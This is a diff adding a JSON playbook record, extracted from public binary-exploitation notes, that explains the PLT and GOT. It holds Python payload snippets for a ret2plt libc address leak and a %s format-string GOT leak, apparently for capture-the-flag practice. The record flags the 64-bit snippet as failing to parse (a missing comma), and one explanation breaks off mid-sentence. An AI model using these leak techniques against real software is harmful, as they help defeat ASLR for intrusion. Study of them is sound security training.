@@ -1,0 +1,168 @@
+{
+  "id": "ir0nstone-cybersec-notes-84532d139f85",
+  "technique_id": "TECH-D9775C0EA7EC612E",
+  "name": "PLT and GOT",
+  "category": "pwn",
+  "schema_category": "binary_exploitation",
+  "subcategory": "rop",
+  "platform": "Unknown",
+  "difficulty": "",
+  "os": "",
+  "services": [
+    "https"
+  ],
+  "technologies": [
+    "Python"
+  ],
+  "description": "The PLT and GOT do the bulk of static linking The PLT resolves actual locations in libc of functions you use and stores them in the GOT Next time that function is called, it reads the address in GOT entry and calls it Calling function@plt is equivalent to calling the function itself An arbitrary read enables you to read the GOT and thus bypass ASLR by calculating libc base",
+  "concept": "The PLT and GOT do the bulk of static linking The PLT resolves actual locations in libc of functions you use and stores them in the GOT Next time that function is called, it reads the address in GOT entry and calls it Calling function@plt is equivalent to calling the function itself An arbitrary read enables you to read the GOT and thus bypass ASLR by calculating libc base",
+  "objective": "Reproduce the documented solution for PLT and GOT and recover the flag.",
+  "prerequisites": [],
+  "indicators": [
+    "ret2plt",
+    "%s format string"
+  ],
+  "flag_method": {
+    "method": "Not explicitly documented in the source.",
+    "format": "not stated"
+  },
+  "lessons_learned": [],
+  "negative_results": [],
+  "source": {
+    "repository": "ir0nstone/cybersec-notes",
+    "url": "https://github.com/ir0nstone/cybersec-notes/blob/9606cbb4d8cbef2cc7f33cc85e3391d218e576fa/binexp/stack/aslr/plt_and_got.md",
+    "author": "ir0nstone",
+    "license": "GPL",
+    "path": "binexp/stack/aslr/plt_and_got.md",
+    "commit": "9606cbb4d8cbef2cc7f33cc85e3391d218e576fa",
+    "retrieved_at": "2026-11-26T11:51:03.955977+00:00",
+    "content_sha256": "d76da1306fd0147fd06bef011fe7b088a9754786b3bf276c5a0cd91ac350f5de",
+    "usage_note": "Derived methodology; source repository license: GPL.",
+    "playbook_sha256": "0e1a2cc56994e0b2839e012080e3d7fa81208b7e5e8a9188bf5f27dde94a3730",
+    "static_validation": {
+      "method": "static_parse_only",
+      "note": "Snippets were parsed by a local interpreter but not executed.",
+      "checked": 2,
+      "passed": 1,
+      "failed": 1,
+      "skipped": 0,
+      "failures": [
+        {
+          "step": 1,
+          "kind": "python",
+          "error": "python: SyntaxError: invalid syntax. Perhaps you forgot a comma? (<step-1>, line 13)"
+        }
+      ]
+    },
+    "extractor_version": "3",
+    "source_urls": [
+      "https://github.com/ir0nstone/cybersec-notes/blob/9606cbb4d8cbef2cc7f33cc85e3391d218e576fa/binexp/stack/aslr/plt_and_got.md"
+    ]
+  },
+  "source_urls": [
+    "https://github.com/ir0nstone/cybersec-notes/blob/9606cbb4d8cbef2cc7f33cc85e3391d218e576fa/binexp/stack/aslr/plt_and_got.md"
+  ],
+  "source_repository": "ir0nstone/cybersec-notes",
+  "author": "ir0nstone",
+  "license": "GPL",
+  "verification": {
+    "status": "imported",
+    "tested": false,
+    "notes": "Extracted from a public write-up; not independently executed. Static parse check: 1/2 snippets parsed; none executed.",
+    "evidence": "",
+    "updated_at": "2026-11-26T11:51:03.956001+00:00"
+  },
+  "validation_status": "unverified",
+  "validation_notes": "Extracted from a public write-up; not independently reproduced or executed in a challenge environment.",
+  "when": {
+    "signals": [
+      "PLT and GOT",
+      "rop",
+      "Unknown"
+    ],
+    "services": [
+      "https"
+    ],
+    "os": ""
+  },
+  "steps": [
+    {
+      "id": "ret2plt",
+      "phase": "analysis",
+      "title": "ret2plt",
+      "action": "A ret2plt is a common technique that involves calling puts@plt and passing the GOT entry of puts as a parameter. This causes puts to print out its own address in libc. You then set the return address to the function you are exploiting in order to call it again and enable you to {% hint style=\"info\" %} flat() packs all the values you give it with p32() and p64() (depending on context) and concatenates them, meaning you don't have to write the packing functions out all the time {% endhint %}",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "# 32-bit ret2plt\npayload = flat(\n    b'A' * padding,\n    elf.plt['puts'],\n    elf.symbols['main'],\n    elf.got['puts']\n)\n\n# 64-bit\npayload = flat(\n    b'A' * padding,\n    POP_RDI,\n    elf.got['puts']\n    elf.plt['puts'],\n    elf.symbols['main']\n)",
+      "language": "python",
+      "tool": "",
+      "expected": "",
+      "next_step": "%s format string",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "s-format-string",
+      "phase": "analysis",
+      "title": "%s format string",
+      "action": "This has the same general theory but is useful when you have limited stack space or a ROP chain would alter the stack in such a way to complicate future payloads, for example when stack pivoting.",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "payload = p32(elf.got['puts'])      # p64() if 64-bit\npayload += b'|'\npayload += b'%3$s'                  # The third parameter points at the start of the buffer\n\n# this part is only relevant if you need to call the function again\n\npayload = payload.ljust(40, b'A')   # 40 is the offset until you're overwriting the instruction pointer\npayload += p32(elf.symbols['main'])\n\n# Send it off...\n\np.recvuntil(b'|')                   # This is not required\nputs_leak = u32(p.recv(4))          # 4 bytes because it's 32-bit",
+      "language": "python",
+      "tool": "",
+      "expected": "",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    }
+  ],
+  "phases": [
+    {
+      "id": "ret2plt",
+      "phase": "analysis",
+      "title": "ret2plt",
+      "action": "A ret2plt is a common technique that involves calling puts@plt and passing the GOT entry of puts as a parameter. This causes puts to print out its own address in libc. You then set the return address to the function you are exploiting in order to call it again and enable you to {% hint style=\"info\" %} flat() packs all the values you give it with p32() and p64() (depending on context) and concatenates them, meaning you don't have to write the packing functions out all the time {% endhint %}",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "# 32-bit ret2plt\npayload = flat(\n    b'A' * padding,\n    elf.plt['puts'],\n    elf.symbols['main'],\n    elf.got['puts']\n)\n\n# 64-bit\npayload = flat(\n    b'A' * padding,\n    POP_RDI,\n    elf.got['puts']\n    elf.plt['puts'],\n    elf.symbols['main']\n)",
+      "language": "python",
+      "tool": "",
+      "expected": "",
+      "next_step": "%s format string",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "s-format-string",
+      "phase": "analysis",
+      "title": "%s format string",
+      "action": "This has the same general theory but is useful when you have limited stack space or a ROP chain would alter the stack in such a way to complicate future payloads, for example when stack pivoting.",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "payload = p32(elf.got['puts'])      # p64() if 64-bit\npayload += b'|'\npayload += b'%3$s'                  # The third parameter points at the start of the buffer\n\n# this part is only relevant if you need to call the function again\n\npayload = payload.ljust(40, b'A')   # 40 is the offset until you're overwriting the instruction pointer\npayload += p32(elf.symbols['main'])\n\n# Send it off...\n\np.recvuntil(b'|')                   # This is not required\nputs_leak = u32(p.recv(4))          # 4 bytes because it's 32-bit",
+      "language": "python",
+      "tool": "",
+      "expected": "",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    }
+  ],
+  "tools": [
+    "python",
+    "gdb",
+    "strings",
+    "file"
+  ],
+  "playbook_type": "challenge",
+  "success_count": 0,
+  "failure_count": 0,
+  "pending_review": [],
+  "created_at": "2026-11-26T11:51:04.233605+00:00",
+  "updated_at": "2026-11-26T11:51:04.233619+00:00"
+}
